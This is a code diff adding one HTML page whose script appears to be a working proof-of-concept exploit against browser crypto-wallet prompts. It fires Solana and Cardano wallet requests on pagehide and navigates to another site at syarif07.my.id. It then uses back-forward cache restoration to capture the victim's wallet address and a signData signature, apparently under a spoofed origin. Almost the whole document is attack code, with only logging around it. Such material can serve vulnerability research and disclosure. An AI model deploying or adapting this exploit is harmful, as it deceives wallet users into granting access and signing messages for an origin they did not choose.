@@ -1,0 +1,50 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Page A</title><style>body{font:18px system-ui;padding:12px;color:#111}button{font-size:19px;padding:14px;width:100%;margin:8px 0}pre{white-space:pre-wrap;word-break:break-all;border:2px solid #333;padding:8px;background:#fff} body{background:#fdecec}</style></head><body>
+<h2>Page A, second tab</h2><p id="h"></p><pre id="o"></pre>
+<script>
+const V = 'https://syarif07.my.id/spoofing/dapp/', q = new URLSearchParams(location.search), m = q.get('m'), size = Math.round(+q.get('mb') * 1048576);
+const o = document.getElementById('o'), t0 = Date.now(), pad = 'x'.repeat(size);
+const tell = x => { if (opener) opener.postMessage(x, location.origin); };
+const log = s => { o.textContent += ((Date.now() - t0) / 1000).toFixed(1) + 's  ' + s + '\n'; tell({ log: s }); };
+document.getElementById('h').textContent = location.host;
+const hex = s => Array.from(new TextEncoder().encode(s), b => b.toString(16).padStart(2, '0')).join('');
+const bech = (hrp, bytes) => {
+  const C = 'qpzry9x8gf2tvdw0s3jn54khce6mua7l', G = [0x3b6a57b2, 0x26508e6d, 0x1ea119fa, 0x3d4233dd, 0x2a1462b3];
+  const poly = v => { let c = 1; for (const x of v) { const t = c >>> 25; c = ((c & 0x1ffffff) << 5) ^ x; for (let i = 0; i < 5; i++) if ((t >>> i) & 1) c ^= G[i]; } return c >>> 0; };
+  const d = []; let acc = 0, n = 0;
+  for (const x of bytes) { acc = (acc << 8) | x; n += 8; while (n >= 5) { n -= 5; d.push((acc >> n) & 31); } acc &= (1 << n) - 1; }
+  if (n) d.push((acc << (5 - n)) & 31);
+  const h = [...hrp].map(c => c.charCodeAt(0)), e = [...h.map(c => c >> 5), 0, ...h.map(c => c & 31)], k = (poly([...e, ...d, 0, 0, 0, 0, 0, 0]) ^ 1) >>> 0;
+  for (let i = 0; i < 6; i++) d.push((k >>> (5 * (5 - i))) & 31);
+  return hrp + '1' + d.map(x => C[x]).join('');
+};
+const toAddr = h => { const b = h.match(/../g).map(x => parseInt(x, 16)); return bech((b[0] & 15) === 1 ? 'addr' : 'addr_test', b); };
+let step = 1, tries = 0, armed = false, res = null, api = null, addr = null;
+const keep = p => { p.then(v => { res = { v }; }, e => { res = { e }; }); };
+const hold = () => { if (pad) window.solana.request({ method: 'x', p: pad }).then(() => {}, () => {}); };
+const wal = () => window.cardano.brave;
+const send = () => {
+  hold();
+  if (m === '1') { keep(window.solana.connect()); return; }
+  if (step === 1) { keep(wal().enable()); return; }
+  wal().enable().then(() => {}, () => {});
+  if (step === 2) keep(api.getChangeAddress());
+  if (step === 3) keep(api.signData(addr, hex('Written by ' + location.host)));
+};
+const leave = () => { res = null; armed = true; tries++; tell({ next: m === '2' && step === 3 ? 45000 : 6000 }); setTimeout(() => { location.href = V; }, 600); };
+const end = s => { log(s); tell({ done: 1 }); };
+const check = () => {
+  if (!res || res.e) { log('step ' + step + ' try ' + tries + ': ' + (res ? 'refused ' + JSON.stringify(res.e) : 'no answer')); if (tries < 4) leave(); else end('stopped'); return; }
+  if (m === '1') { end('A has the Solana address: ' + res.v.publicKey.toString()); return; }
+  if (step === 1) { api = res.v; log('A has the Cardano api'); }
+  if (step === 2) { addr = toAddr(res.v); log('A has the Cardano address: ' + addr.slice(0, 30) + '...'); }
+  if (step === 3) { end('A has the signature: ' + JSON.stringify(res.v).slice(0, 60) + '...'); return; }
+  step++; tries = 0; leave();
+};
+addEventListener('pagehide', () => { if (armed) { armed = false; send(); } });
+addEventListener('pageshow', async e => {
+  if (e.persisted) { log('back, kept'); setTimeout(check, 700); return; }
+  if (!window.solana) { log('no wallet'); return; }
+  let own = 'no'; try { if (m === '1') await window.solana.connect({ onlyIfTrusted: true }); else if (!(await wal().isEnabled())) throw 0; own = 'yes'; } catch (x) {}
+  log('own permission: ' + own); leave();
+});
+</script></body></html>
